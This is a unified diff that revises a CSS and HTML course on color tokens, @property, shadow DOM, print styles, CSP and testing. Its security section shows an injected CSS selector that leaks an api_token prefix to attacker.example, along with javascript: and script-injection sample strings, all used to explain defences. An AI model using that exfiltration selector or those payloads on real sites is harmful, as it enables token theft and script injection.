+3. Useful fact: on any solid color, black or white (the better one) has at least `4.58:1` in the WCAG formula, so AA for normal text is always possible. AAA (`7:1`) is not. Text on middle tones such as `#777777` still looks weak, so prefer larger or bolder text there.
+4. It knows only the two colors that you give it. Text over a photo or a gradient still needs a solid or half-transparent layer behind it.
+
+```css
+.tag {
+    background: var(--tag-color, #0f766e);
+    color: white; /* fallback for older browsers */
+    color: contrast-color(var(--tag-color, #0f766e));
+}
+```
+
 ### Questions
 
 1. Generate an Accessible Multi-Hue Status Pill System From One `--hue` Token (`oklch` + `color-mix`)
 
 ```text
 Scenario: Build `.status-pill` variants (`success`, `warning`, `info`, `purple`) where changing ONLY `--hue` (`155`, `80`, `240`, `305`) automatically computes:
-  1. High-contrast foreground text (`L = 0.80` in dark mode, `L = 0.34` in light mode via `light-dark()`).
+  1. High-contrast foreground text (`L = 0.80` in dark mode, `L = 0.36` in light mode via `light-dark()`).
   2. A soft `14%` translucent surface tint and `32%` border via `color-mix(in oklch, ...)`.
   All four hues must maintain uniform perceived brightness and pass WCAG AA!
 ```
@@ -8444,7 +9652,7 @@ Lock perceptual lightness `L` (`0.36` on light surfaces, `0.80` on dark surfaces
 <span class="status-pill" data-tone="warning">Degraded</span>
 <span class="status-pill" data-tone="info">Syncing</span>
 <span class="status-pill" data-tone="purple">Canary</span>
-<!-- All 4 hues render with uniform perceived brightness and >= 5.5:1 text contrast in both Light & Dark modes! -->
+<!-- Measured text contrast on the tinted pill: dark mode (#0f172a page) 7.0 to 7.6, light mode (#ffffff page) 7.7 to 9.0 -->
 ```
 
 ```css
@@ -8482,7 +9690,7 @@ Scenario: `linear-gradient(90deg, #06b6d4, #f43f5e)` mixes complementary cyan an
 
 #### 1. Baseline: Default sRGB Rectangular Interpolation **Washed-Out Grey Center**
 
-Straight-line interpolation between opposite sRGB corners passes right through the achromatic grey axis `(128, 128, 128)`!
+Straight-line interpolation between nearly opposite sRGB colors passes close to the grey axis. The middle of this gradient is `rgb(125 123 153)`, almost pure grey.
 
 ```html
 <div class="banner-muddy"></div>
@@ -8535,18 +9743,19 @@ Updating `--brand: #a855f7` while forgetting `--brand-rgb` leaves teal focus rin
 
 #### 2. Optimal: Single `--brand` Token + `oklch(from var(--brand) ...)` Relative Color Syntax **1 Single Source of Truth**
 
-Derive hover (`l + 0.06`), active (`l - 0.05`), and `25%` alpha ring directly from `--brand`!
+Derive hover (`l + 0.06`), active (`l - 0.05`), and `25%` alpha ring directly from `--brand`! The text color must follow the brand too: the dark text `#042f2e` has 7.8:1 on teal but only 3.7:1 on purple. `contrast-color()` picks black or white, whichever is easier to read.
 
 ```html
 <button class="btn-modern" type="button" style="--brand: #a855f7">Save Policy</button>
-<!-- Passing ANY single valid CSS color to --brand updates fill, hover, press, and 25% focus glow automatically! -->
+<!-- Passing ANY single valid CSS color to --brand updates fill, text, hover, press, and 25% focus glow -->
 ```
 
 ```css
 .btn-modern {
-    --brand: #2dd4bf;
+    --brand: #2dd4bf; /* default; style="--brand: ..." on the element wins */
     background: var(--brand);
     color: #042f2e;
+    color: contrast-color(var(--brand)); /* Baseline since April 2026; older browsers keep the line above */
     transition: background-color 140ms ease, box-shadow 140ms ease;
 }
 
@@ -8678,7 +9887,7 @@ Declare `font-weight: 100 900` + `font-synthesis: none`, and reserve the exact b
 ```css
 @font-face {
     font-family: "InterVar";
-    src: url("/fonts/inter-var.woff2") format("woff2-variations");
+    src: url("/fonts/inter-var.woff2") format("woff2");
     font-weight: 100 900; /* Unlocks full continuous variable weight axis! */
     font-display: swap;
 }
@@ -8811,13 +10020,15 @@ Browsers inspect DOM text characters against `unicode-range` and download a shar
 Raw `--custom-properties` are **untyped string token streams**: the browser does not know that `--spin: 0deg` is an angle or `--glow: #2dd4bf` is a color, so it **cannot interpolate `--spin` smoothly inside `conic-gradient(from var(--spin), ...)`**, and every mutation on `:root` cascades down through every node in the subtree. **`@property`** (CSS Properties and Values API) upgrades custom properties into **first-class typed, validated, animatable CSS properties**!
 
 1. **The Three Mandatory `@property` Descriptors:**
-   - **`syntax`:** Type contract (`"<color>"`, `"<length>"`, `"<percentage>"`, `"<length-percentage>"`, `"<angle>"`, `"<number>"`, `"<integer>"`, or `"*"` universal). If someone assigns an invalid value (`--spin: banana`), the parser rejects it safely back to `initial-value` (or inherited value) instead of breaking `var(--spin)` consumers at computed-value time!
+   - **`syntax`:** Type contract (`"<color>"`, `"<length>"`, `"<percentage>"`, `"<length-percentage>"`, `"<angle>"`, `"<number>"`, `"<integer>"`, or `"*"` universal). If someone assigns an invalid value (`--spin: banana`), the property falls back to `initial-value` (or to the inherited value with `inherits: true`), so every `var(--spin)` still gets a valid angle. It does **not** fall back to an earlier `--spin: 90deg` in the cascade: that rule has already lost.
    - **`inherits: true | false`:** Setting **`inherits: false`** on local animation or component variables (like `--angle` on a spinning card border or `--mouse-x` on a spotlight) tells the engine **not to propagate updates down to 500 descendant nodes** — slashing style-recalculation cost!
-   - **`initial-value`:** Mandatory guaranteed-valid default (e.g. `0deg`, `#2dd4bf`, `0px`; note: `initial-value` must be computationally independent — write `0px`, not `1rem` or `var(--other)`!).
+   - **`initial-value`:** Guaranteed-valid default (e.g. `0deg`, `#2dd4bf`, `0px`), required for every `syntax` except `"*"`. It must be computationally independent: write `0px`, not `1rem` or `var(--other)`, or the browser ignores the whole `@property` rule.
 2. **Three-Tier Production Design Token Architecture:**
    - **Tier 1 — Primitive (Option) Tokens (`--teal-400`, `--slate-950`, `--space-4`):** Raw palette & scale values. **Components NEVER reference Tier 1 directly!** (Otherwise dark mode becomes impossible because `--slate-950` is always dark!)
    - **Tier 2 — Semantic (Decision) Tokens (`--bg-surface`, `--bg-elevated`, `--fg-primary`, `--fg-muted`, `--border-subtle`, `--accent-primary`):** Intent-named aliases pointing to Tier 1 primitives (or `light-dark()`). Switching themes remaps **only Tier 2**, re-theming 200 components simultaneously!
    - **Tier 3 — Component Tokens (`--btn-bg: var(--accent-primary)`, `--card-pad: var(--space-5)`):** Scoped override hooks for high-reuse components without exposing internal implementation details.
+
+> **Diagram:** `token-tiers` — Themes Change Only the Middle Row of Design Tokens. `--teal-700` → `--accent-action` → `.btn background`; only the middle row differs per theme.
 
 ```text
 Example 1: Three-Tier Design Token Flow Across Light, Dark & High-Contrast Themes
@@ -8870,6 +10081,36 @@ console.log(
 >
 > Register high-frequency pointer/scroll custom properties (`--pointer-x`, `--pointer-y`) with **`inherits: false`** via `@property`: when JavaScript updates `card.style.setProperty("--pointer-x", ...)` at 120 Hz, `inherits: false` prevents the browser from dirtying style on the 80 child elements inside `card`!
 
+#### Logic in CSS: `if()`, `@function` and Typed `attr()`
+
+1. **`if()`** chooses a value inside a declaration: `padding: if(style(--density: compact): 8px; else: 24px)`. It can test custom properties, media queries and feature support. Unlike `@container style()`, it can read a custom property on the **same** element.
+2. **`@function`** gives a calculation a name. Parameters and the result can have types, so a wrong value is found early.
+3. **Typed `attr()`** reads an HTML attribute as a number, length, percentage or color: `inline-size: attr(data-pct type(<percentage>), 0%)`. The plain `attr()` in `content` returned only text.
+4. Support at the end of 2026: typed `attr()` in all browsers since December 2026; `if()` in Chrome 137 and Safari 27.3; `@function` in Chrome 139 and Safari 27.3; Firefox has neither of the last two.
+5. An unknown function makes the declaration invalid, so write a normal value before it. For values inside a custom property this does not work, because every token is valid there: use `@supports`.
+
+```css
+/* Named calculation: a fluid size between two limits */
+@function --fluid(--min <length>, --max <length>) returns <length> {
+    result: clamp(var(--min), 2.5vw + 1rem, var(--max));
+}
+
+h1 {
+    font-size: clamp(1.75rem, 2.5vw + 1rem, 3.25rem); /* fallback */
+    font-size: --fluid(1.75rem, 3.25rem); /* 46px at a 1200px viewport */
+}
+
+.row {
+    padding: 24px; /* fallback */
+    padding: if(style(--density: compact): 8px; else: 24px);
+}
+
+/* <div class="bar" data-pct="82%"> is 164px wide in a 200px parent */
+.bar {
+    inline-size: attr(data-pct type(<percentage>), 0%);
+}
+```
+
 ### Questions
 
 1. Smoothly Animated Rotating Gradient Border Card Using `@property --border-angle`
@@ -8898,9 +10139,9 @@ Untyped custom properties interpolate discretely at `50%` progress, and `0deg` l
 }
 ```
 
-#### 2. Optimal: `@property --border-angle` (`syntax: "<angle>"`, `inherits: false`) + Dual `background-clip` Border **Silky 120fps Orbit**
+#### 2. Optimal: `@property --border-angle` (`syntax: "<angle>"`, `inherits: false`) + Dual `background-clip` Border **Smooth Rotation**
 
-Registering `<angle>` teaches the animation engine how to interpolate `0deg → 360deg` continuously, while `padding-box` + `border-box` layered backgrounds draw a crisp `1.5px` gradient border without extra wrapper `<div>`s!
+Registering `<angle>` teaches the animation engine how to interpolate `0deg → 360deg` continuously, while `padding-box` + `border-box` layered backgrounds draw a crisp `1.5px` gradient border without extra wrapper `<div>`s! Know the cost: animating a custom property runs on the main thread and repaints the card on every frame. One highlighted card is fine; for a whole grid, rotate a pseudo-element with `transform` instead.
 
 ```html
 <article class="ai-card">
@@ -9026,7 +10267,7 @@ Interpolate `--num` as a typed `<integer>`, display it via `counter-reset: val v
 
 ```html
 <span class="score-counter" style="--target: 98" role="img" aria-label="Uptime score: 98%"></span>
-<!-- Screen reader reads calm "Uptime score: 98%"; sighted view ticks 0% -> 98% smoothly in pure CSS! -->
+<!-- Screen reader reads calm "Uptime score: 98%"; sighted view counts 0% -> 98% when the badge first appears -->
 ```
 
 ```css
@@ -9047,6 +10288,19 @@ Interpolate `--num` as a typed `<integer>`, display it via `counter-reset: val v
 .score-counter::after {
     content: counter(score) "%" / "";
 }
+
+/* Without this rule nothing animates on page load: a transition needs an old value to start from */
+@starting-style {
+    .score-counter {
+        --num: 0;
+    }
+}
+
+@media (prefers-reduced-motion: reduce) {
+    .score-counter {
+        transition: none;
+    }
+}
 ```
 
 ---
@@ -9058,8 +10312,8 @@ Interpolate `--num` as a typed `<integer>`, display it via `counter-reset: val v
 ### Theory
 
 - **BEM Naming Contract** `.block__element--modifier` <!-- good -->
-- **CSS Modules Hash** `.card_x9f2a` `(0, 1, 0)` <!-- great -->
-- **Utility CSS Bundle Scaling** `O(1) Plateau (~12–25 KB)` <!-- great -->
+- **CSS Modules Hash** `.card_x9f2a = (0, 1, 0)` <!-- great -->
+- **Utility CSS Bundle Scaling** `O(1) Plateau (~10–25 KB)` <!-- great -->
 - **Shadow DOM Style Piercing** `--custom-props + ::part()` <!-- great -->
 
 In a 500-line stylesheet, *any* CSS convention works. In a 300-engineer product alive for eight years, global CSS suffers from **append-only fear**: nobody dares delete `.modal-header h3` because nobody knows which of 400 routes accidentally depends on it! Understanding the trade-offs of the four major CSS architectures — plus **Web Components Shadow DOM** encapsulation — lets you pick the right boundary for every codebase.
@@ -9077,6 +10331,8 @@ In a 500-line stylesheet, *any* CSS convention works. In a 300-engineer product 
      3. **`::slotted(h3)`** styles top-level light-DOM children projected into `<slot>` (note: `::slotted()` only reaches **direct top-level slotted elements**, never nested grandchildren inside slotted markup!).
      4. **`part="button"` + `acme-dialog::part(button)`** exposes explicit, documented styling hooks to outer consumers while keeping internal DOM refactoring private!
      5. **`new CSSStyleSheet()` + `shadowRoot.adoptedStyleSheets = [sheet]`** shares **one parsed in-memory stylesheet instance** across 1,000 `<acme-badge>` instances with zero `<style>` tag duplication!
+
+> **Diagram:** `shadow-boundary` — What Crosses the Shadow DOM Boundary. Page selectors are blocked; inherited properties, custom properties and `::part()` pass.
 
 ```text
 Example 1: What Crosses vs Stops at a Web Component `#shadow-root` Boundary
@@ -9122,6 +10378,28 @@ console.log([
 > **Warning**
 >
 > Never write `::slotted(div span)` expecting to style a nested `<span>` inside a slotted `<div>`! Per the CSS Scoping spec, `::slotted()` **only accepts a compound selector matching the top-level slotted element itself**, never descendant combinators.
+
+#### Declarative Shadow DOM and `@scope`: Two Lighter Options
+
+1. **Declarative shadow DOM** lets the server send the shadow tree as HTML. The component is styled before any script runs. All browsers since February 2024.
+2. A script can add behavior later: in the `connectedCallback`, `this.shadowRoot` already exists, so do not call `attachShadow()` again without a check.
+3. **`@scope`** gives you a limit for selectors without a shadow root. Global styles still reach the inside, forms and `id` references work as usual, and there is no script. All browsers since March 2026.
+4. **When to use what:** Shadow DOM for widgets that run on pages you do not control. `@scope`, CSS Modules or a naming rule for components inside your own application.
+
+```html
+<acme-badge>
+    <template shadowrootmode="open">
+        <style>
+            :host { display: inline-block; }
+            :host([hidden]) { display: none; }
+            span { padding: 2px 8px; border-radius: 6px; background: #0f766e; color: #ffffff; }
+        </style>
+        <span><slot></slot></span>
+    </template>
+    Beta
+</acme-badge>
+<!-- The badge is styled without JavaScript; <span> rules cannot leak into the page -->
+```
 
 ### Questions
 
@@ -9261,7 +10539,7 @@ Re-parsing stylesheet text on every pointer event stalls INP and balloons CSSOM 
 ```javascript
 // Anti-pattern: stringifying & injecting new CSS class rules on every mouse move
 const dynamicRule = `.card-dyn-142-88 { background: radial-gradient(circle at 142px 88px, #2dd4bf22, transparent); }`;
-console.log(dynamicRule.length); // 99
+console.log(dynamicRule.length); // 95
 ```
 
 #### 2. Optimal: Static Stylesheet Rule + `@property` (`inherits: false`) `--spot-x` / `--spot-y` **Zero CSS Rule Parsing**
@@ -9358,6 +10636,32 @@ console.log(survivesForcedColors({ outlineStyle: "solid", borderWidthPx: 1, boxS
 > **Warning**
 >
 > Always test **Cmd/Ctrl + P (Print Preview)** on dashboard shells! Fixed `100dvh` + `overflow-y: auto` wrappers are the #1 reason enterprise invoice and report pages print only the first viewport screen and truncate the rest of the document.
+
+#### Page Numbers and Headers With Page-Margin Boxes
+
+1. `@page` can fill the margin area of each printed page: `@top-left`, `@bottom-center`, `@bottom-right` and more. Only Chromium browsers support this (Chrome 131). Safari and Firefox print the page without these texts.
+2. `counter(page)` is the current page and `counter(pages)` the total.
+3. `@page :first` styles only the first page, for example without a page number.
+4. A named page (`page: wide-table` on an element and `@page wide-table { size: A4 landscape; }`) prints one wide table in landscape format.
+5. `thead` repeats on every page by itself. So a long table needs a real `<thead>`.
+
+```css
+@page {
+    size: A4;
+    margin: 20mm 16mm;
+
+    @bottom-right {
+        content: "Page " counter(page) " of " counter(pages);
+        font-size: 9pt;
+    }
+}
+
+@page :first {
+    @bottom-right {
+        content: "";
+    }
+}
+```
 
 ### Questions
 
@@ -9610,16 +10914,16 @@ Even with zero JavaScript execution allowed, raw HTML attributes and attacker-co
    - **Defences:** Serve HTTP CSP **`Content-Security-Policy: frame-ancestors 'none'`** (or `'self'`, superseding `X-Frame-Options: DENY`). Conversely, when *you* embed untrusted third-party previews, lock `<iframe sandbox="">` (granting minimal flags — and **never combine `allow-scripts` + `allow-same-origin` on a same-origin iframe**, because the framed script can reach up to `window.parent` and strip its own `sandbox` attribute!).
 4. **Why `:visited` Restricts CSS Properties & Lies in `getComputedStyle()`:**
    - In the 2000s, malicious sites rendered 10,000 hidden bank/health links with `a:visited { background-image: url(...); width: 200px; }` and read `offsetWidth` or `getComputedStyle(a).color` in 5 milliseconds to steal a visitor's entire browsing history!
-   - Modern browsers enforce **`:visited` Privacy Isolation** (plus partitioned triple-key `:visited` caches): `a:visited` can **only** modify solid color properties (`color`, `background-color`, `border-color`, `outline-color`, SVG `fill`/`stroke` — zero `background-image`, zero `opacity`, zero box dimensions!), and **`getComputedStyle(link).color` ALWAYS lies and returns the unvisited `:link` color** to JavaScript!
+   - Modern browsers enforce **`:visited` Privacy Isolation** (Chrome 136+ also colors a link as visited only if you followed it from this same site before): `a:visited` can **only** modify solid color properties (`color`, `background-color`, `border-color`, `outline-color`, SVG `fill`/`stroke` — zero `background-image`, zero `opacity`, zero box dimensions!), and **`getComputedStyle(link).color` ALWAYS lies and returns the unvisited `:link` color** to JavaScript!
 
 ```text
 Example 1: CSS Attribute-Selector Secret Exfiltration & Why CSP Stops It
 
-Page DOM:  <input name="api_token" value="sk_7b...">
+Page DOM:  <input name="api_token" value="a9f3...">
 
 Injected Untrusted CSS:
-  input[name="api_token"][value^="sk_7"] {
-      background: url("https://attacker.example/steal?prefix=sk_7");
+  input[name="api_token"][value^="a9f3"] {
+      background: url("https://attacker.example/steal?prefix=a9f3");
   }
 
 How Strict CSP Defeats Both Stages:
@@ -9637,22 +10941,21 @@ How Strict CSP Defeats Both Stages:
 > **Interactive animation:** `t41-css-security-privacy`
 
 ```javascript
-// Hardened href allowlist validator stripping ASCII control/whitespace obfuscation ("java\nscript:")
-function isSafeHref(rawHref) {
-    const cleaned = String(rawHref)
-        .replace(/[\u0000-\u0020]+/g, "")
-        .toLowerCase();
-    return (
-        cleaned.startsWith("https://") ||
-        cleaned.startsWith("http://") ||
-        cleaned.startsWith("mailto:") ||
-        cleaned.startsWith("/") ||
-        cleaned.startsWith("#")
-    );
+// Allowlist check with the same URL parser that the browser uses for navigation
+const SAFE_PROTOCOLS = new Set(["https:", "http:", "mailto:"]);
+function isSafeHref(rawHref, base = "https://techtoday.example/") {
+    try {
+        return SAFE_PROTOCOLS.has(new URL(rawHref, base).protocol); // relative URLs get the base's https:
+    } catch {
+        return false;
+    }
 }
 
 console.log(isSafeHref("  java\nscript:alert(1)"));       // false
 console.log(isSafeHref("https://techtoday.example/docs")); // true
+console.log(isSafeHref("/docs"));                          // true
+// "//evil.example" is a safe link, but as a redirect target it leaves your site: also compare the host there
+console.log(new URL("//evil.example/login", "https://techtoday.example/").host); // evil.example
 ```
 
 - **Strength — Nonce-based CSP (`style-src 'self' 'nonce-...'`) + `frame-ancestors 'none'` closes entire classes of CSS injection and UI redressing at the browser engine level.** Zero client-side sanitization regex fragility.
@@ -9661,6 +10964,32 @@ console.log(isSafeHref("https://techtoday.example/docs")); // true
 > **Warning**
 >
 > Never write `<iframe src="/untrusted-preview.html" sandbox="allow-scripts allow-same-origin">` when `/untrusted-preview.html` is served from **your own origin**! Same-origin + `allow-scripts` lets code inside the iframe execute `window.frameElement.removeAttribute("sandbox")` and reload itself completely unsandboxed! Host untrusted HTML previews on an isolated sandbox domain (`usercontent-sandbox.example`) or omit `allow-same-origin`.
+
+#### A Strict `style-src` Also Blocks `style="..."` Attributes
+
+1. With `style-src 'self' 'nonce-r4nd0m'` the browser accepts style sheets from your site and `<style nonce="r4nd0m">`. It **refuses every `style` attribute in the HTML**. A nonce does not help there, because an attribute cannot have one.
+2. That matters for the pattern `style="--score: 82"`, which this course uses often. The page shows no error to the user, only the default value.
+3. Changes through the CSSOM are allowed: `el.style.setProperty("--score", "82")` works under the strict policy. `el.setAttribute("style", ...)` does not.
+4. Options: set the value from a script, use `data-score="82"` with typed `attr()` (Topic 38), or allow only attributes with `style-src-attr 'unsafe-inline'`. The last one keeps injected `<style>` elements blocked.
+
+#### Sanitizer API and Trusted Types
+
+1. **`element.setHTML(html)`** inserts HTML and removes scripts, event handler attributes and `javascript:` links in the browser itself. Chrome 146 and Firefox 148; not in Safari at the end of 2026. Until then, use a maintained library such as DOMPurify.
+2. **`setHTMLUnsafe()`** does the opposite: it inserts everything and also reads declarative shadow DOM. Only for HTML that you fully trust.
+3. **Trusted Types:** With the header `require-trusted-types-for 'script'`, assigning a normal string to `innerHTML` throws an error. Only values from a policy that you wrote are accepted, so a reviewer must check one place instead of the whole code base. All browsers since February 2026.
+
+```javascript
+// Browser code: one function for all user-written HTML
+function renderUserHtml(target, html) {
+    if (typeof target.setHTML === "function") {
+        target.setHTML(html);
+    } else {
+        target.textContent = html; // safe fallback: show the source instead of running it
+    }
+}
+// renderUserHtml(box, '<b onclick="steal()">Hi</b><script>steal()</script>')
+// box.innerHTML in Chrome -> <b>Hi</b>
+```
 
 ### Questions
 
@@ -9809,6 +11138,51 @@ function buildSecurityHeaders(nonce) {
 console.log(buildSecurityHeaders("9f82a1")["X-Content-Type-Options"]); // nosniff
 ```
 
+4. After the New Security Header, All Progress Rings Show 0%
+
+```text
+Scenario: The team deploys  Content-Security-Policy: default-src 'self'; style-src 'self' 'nonce-...'.
+All pages look fine, but every ring that uses  <div class="quota-ring" style="--pct: 75">  is empty.
+The console shows: "Applying inline style violates the following Content Security Policy directive".
+Fix it without giving up the protection against injected <style> elements.
+```
+
+#### 1. Baseline: `'unsafe-inline'` in `style-src` **Rings Work, Protection Is Gone**
+
+This allows injected `<style>` blocks again, so the CSS exfiltration attack from the theory part is possible. In addition, browsers ignore `'unsafe-inline'` when the same directive contains a nonce, so the change may do nothing at all.
+
+```bash
+curl -sI https://app.acme.example/ | grep -i "content-security-policy"
+# content-security-policy: default-src 'self'; style-src 'self' 'unsafe-inline'
+```
+
+#### 2. Optimal: Move the Value Out of the `style` Attribute **Strict Policy Stays**
+
+Option A needs no script and no policy change: put the number in a `data-` attribute and read it with typed `attr()`. Option B works in older browsers too: a small script copies the value through the CSSOM, which the policy allows. Option C, `style-src-attr 'unsafe-inline'`, is acceptable when a framework writes hundreds of `style` attributes.
+
+```html
+<div class="quota-ring" data-pct="75" role="progressbar"
+    aria-label="Storage quota used" aria-valuenow="75" aria-valuemin="0" aria-valuemax="100">
+    <span>75%</span>
+</div>
+```
+
+```css
+/* Option A */
+.quota-ring {
+    --pct: attr(data-pct type(<number>), 0);
+}
+```
+
+```javascript
+// Option B, browser code: element.style is allowed by a strict style-src
+function applyRingValues(root) {
+    root.querySelectorAll(".quota-ring[data-pct]").forEach((el) => {
+        el.style.setProperty("--pct", el.dataset.pct);
+    });
+}
+```
+
 ---
 
 <a id="unit-8"></a>
@@ -9834,7 +11208,7 @@ Guessing by randomly tossing `display: flex`, `width: 100%`, and `z-index: 999` 
 
 1. **Workflow 1 — Computed Cascade & `@layer` Tree ("Why Is My Property Crossed Out?"):**
    - Open **Elements → Computed** (not just Styles!), search the exact property (`color`, `display`, `width`), and **expand the disclosure arrow** next to it: DevTools lists every competing rule from **highest cascade winner down to losers**, showing the exact file, line number, `@layer`, and specificity!
-   - Open the **Layers** 3D/tree view to inspect your exact `@layer` precedence order and spot accidental **unlayered** stylesheets sitting above `@layer utilities`.
+   - Use the **Toggle CSS layers view** button in the Styles pane to see your exact `@layer` order and spot accidental **unlayered** stylesheets sitting above `@layer utilities`. (The separate **Layers** panel shows compositor layers, not `@layer`.)
    - When an authored property like `width: 240px` or `top: 12px` is dimmed with an **`ⓘ` info badge**, hover the `ⓘ`: Chrome/Firefox DevTools explains the exact CSS spec invariant blocking it (*"`width` has no effect on `display: inline` elements"* or *"`align-content` has no effect on single-line `flex-wrap: nowrap` containers"*!).
 2. **Workflow 2 — Persistent Grid, Subgrid, Flex & Container Overlays:**
    - Click the **`[grid]`**, **`[subgrid]`**, **`[flex]`**, or **`[container]`** pill badges right on DOM nodes in the Elements tree (or open the **Layout** sub-pane to turn on **multiple overlays simultaneously** in distinct colors!). Inspect positive/negative line numbers (`1..-1`), named grid areas, `fr` vs `px` resolved track sizes, and `gap` hatching visually on page.
@@ -9891,7 +11265,20 @@ console.log(
 
 > **Tip**
 >
-> Need to inspect a JS-driven popover that closes the instant your mouse clicks inside DevTools? Open the popover in the page, then press **`F8`** (or `Cmd + \` on macOS while **Sources** panel is open) to **pause JavaScript execution** — `blur`/`mouseleave` handlers freeze completely while you inspect HTML & CSS freely in Elements!
+> Need to inspect a popover or menu that closes the instant your mouse clicks inside DevTools? First try **Rendering → Emulate a focused page**: the page no longer notices that it lost focus. If a script still closes it, open the popover in the page, then press **`F8`** (or `Cmd + \` on macOS while **Sources** panel is open) to **pause JavaScript execution** — `blur`/`mouseleave` handlers freeze completely while you inspect HTML & CSS freely in Elements!
+
+#### Vertical Centering Without Flexbox
+
+1. `align-content` has worked on normal **block** containers in all browsers since April 2024. `align-content: center` on a card with a fixed or minimum height centers its content. No Flexbox or Grid is needed.
+2. That changes an old DevTools message: `align-content` still does nothing on a single-line Flex container, but it is fine on `display: block`.
+
+```css
+.empty-state {
+    min-block-size: 12rem;
+    align-content: center; /* display: block is enough */
+    text-align: center;
+}
+```
 
 ### Questions
 
@@ -10062,11 +11449,11 @@ Translating a fixed-width bar via `transform: translateX()` moves the existing G
 Shipping resilient HTML and CSS across Chrome, Safari, Firefox, mobile WebViews, and assistive technologies combines three engineering habits: **Positive `@supports` Progressive Enhancement**, **Deterministic Visual Regression Testing**, and knowing **what automated `axe-core` accessibility linters CANNOT catch**.
 
 1. **Progressive Enhancement With `@supports` (Property & `selector()` Queries):**
-   - **Rule 1 — Always author the universally supported fallback FIRST, then enhance inside positive `@supports (...)`!** Avoid putting critical fallback styles inside `@supports not (display: subgrid)`: if an older embedded WebView doesn't understand `@supports` or a newer `selector(...)` function syntax, it skips `@supports not (...)` completely!
+   - **Rule 1 — Always author the universally supported fallback FIRST, then enhance inside positive `@supports (...)`!** Avoid putting critical fallback styles inside `@supports not (grid-template-rows: subgrid)`: if an older embedded WebView doesn't understand `@supports` or a newer `selector(...)` function syntax, it skips `@supports not (...)` completely!
    - **Property test:** `@supports (text-wrap: balance) { ... }` or `@supports (backdrop-filter: blur(8px)) { ... }` (providing a higher-opacity `#11151af0` solid fallback outside `@supports` and lowering alpha to `#11151ab8` *only inside* `@supports (backdrop-filter: blur(12px))` so fallback browsers stay readable!).
    - **Selector test:** **`@supports selector(:has(> img))`** tests whether the engine parses a modern selector before applying dependent layout overrides!
 2. **Automated vs Manual Accessibility Auditing (The `57%` Ceiling):**
-   - Automated CI tools (**Playwright + `@axe-core/playwright`**, Lighthouse) reliably catch deterministic DOM violations: missing `<img alt>`, missing `<label>`, duplicate IDs, skipped headings, focusable `aria-hidden="true"`, and static WCAG text-contrast ratios (~30–57% of total WCAG issues by volume).
+   - Automated CI tools (**Playwright + `@axe-core/playwright`**, Lighthouse) reliably catch deterministic DOM violations: missing `<img alt>`, missing `<label>`, invalid ARIA attributes, skipped headings (as a best-practice warning), focusable `aria-hidden="true"`, and static WCAG text-contrast ratios (~30–57% of total WCAG issues by volume).
    - **What automated scanners CANNOT catch (requiring a 2-minute keyboard + screen-reader check!):**
      1. *Meaningless alt text* (`alt="image_final_v2.png"` passes `axe-core` with 100/100!).
      2. *Broken keyboard traps, illogical visual vs `Tab` order (`grid-auto-flow: dense`), or focus dropping to `<body>` after closing a modal.*
@@ -10122,6 +11509,47 @@ console.log(computeHeaderReadability(false, "coupled"));   // legible-opaque-fal
 >
 > Also check **`@media (prefers-reduced-transparency: reduce)`** on frosted-glass headers! Users who enable OS *"Reduce Transparency"* in macOS/Windows accessibility settings explicitly need solid opaque `0.96+` surfaces instead of `0.65` translucent glass!
 
+#### Baseline: Decide With Data When a Feature Is Safe
+
+1. **Baseline** is a shared definition of "works in all major browsers": Chrome, Edge, Firefox and Safari, on desktop and phone.
+2. **Newly available:** The feature works in the latest version of all of them. **Widely available:** 30 months have passed since then, so most older versions are covered too. **Limited availability:** at least one of them does not have it.
+3. You see the status on MDN, on caniuse.com, in the CSS tooltips of editors such as VS Code, and in tools such as ESLint and Stylelint.
+4. Baseline is about browsers, not about assistive technology or your visitors. Check your own analytics: an internal tool on current Chrome and a government site have different answers.
+5. Three questions for every feature: What does the page look like without it? Can `@supports` test it? Who will remove the fallback later?
+
+#### Support Snapshot: December 2026
+
+Checked with the public `web-features` data set. The month is the date when the last major browser added the feature.
+
+1. **Widely available (use it):** nesting, `:has()`, subgrid, size container queries, `@layer`, `color-mix()`, `oklch()`, `light-dark()`, `dvh`/`svh`, `inert`, `text-wrap: balance`, `:user-invalid`, CSS masks, declarative shadow DOM.
+2. **Newly available (use it with a simple fallback):** `popover` (January 2025), `@starting-style` (August 2024), relative colors (September 2024), `content-visibility` (September 2025), view transitions in one page (October 2025), `command`/`commandfor` (December 2025), `shape()` (February 2026), `@scope` (March 2026), `contrast-color()` (April 2026), style queries (May 2026), `field-sizing` (June 2026), `sibling-index()` and `text-box` (August 2026), scroll-driven animations (October 2026), anchor positioning, cross-document view transitions, typed `attr()`, `popover="hint"` and `closedby` (December 2026).
+3. **Limited (only as an extra):** customizable `<select>` (no Firefox), `if()` and `@function` (no Firefox), `corner-shape` (no Firefox), `text-wrap: pretty` (no Firefox), `setHTML()` (no Safari), `grid-lanes` (Safari only); and only in Chromium: `interpolate-size`, scroll-state queries, `::scroll-button`, `reading-flow`, `focusgroup`, `interestfor`, `overlay`.
+4. This list becomes old quickly. Look up the current state before you decide.
+
+#### A Real Playwright Test With `axe` and a Screenshot
+
+```javascript
+// tests/overview.spec.js   npm i -D @playwright/test @axe-core/playwright
+import { test, expect } from "@playwright/test";
+import AxeBuilder from "@axe-core/playwright";
+
+for (const colorScheme of ["light", "dark"]) {
+    test(`overview page, ${colorScheme}`, async ({ page }) => {
+        await page.emulateMedia({ colorScheme, reducedMotion: "reduce" });
+        await page.goto("/overview");
+        await page.evaluate(() => document.fonts.ready);
+
+        const results = await new AxeBuilder({ page }).withTags(["wcag2a", "wcag2aa", "wcag22aa"]).analyze();
+        expect(results.violations).toEqual([]);
+
+        await expect(page).toHaveScreenshot(`overview-${colorScheme}.png`, {
+            animations: "disabled",
+            mask: [page.locator("[data-live-metric]")], // values that change on every run
+        });
+    });
+}
+```
+
 ### Questions
 
 1. Build a Coupled `@supports` + `prefers-reduced-transparency` Frosted Sticky Navbar That Never Renders Illegible Text
@@ -10148,9 +11576,9 @@ Without an active Gaussian blur behind it, `0.55` alpha turns scrolling body par
 }
 ```
 
-#### 2. Optimal: Solid `0.96` Base → `@supports (backdrop-filter: blur(14px))` Inside `prefers-reduced-transparency: no-preference` **100% Legible Everywhere**
+#### 2. Optimal: Solid `0.96` Base → Glass Inside `@supports` → Solid Again for `prefers-reduced-transparency: reduce` **100% Legible Everywhere**
 
-Default to a near-opaque `#0f172af5` bar, and drop alpha to `0.68` + `blur(14px)` strictly when **both** browser support and user transparency comfort hold!
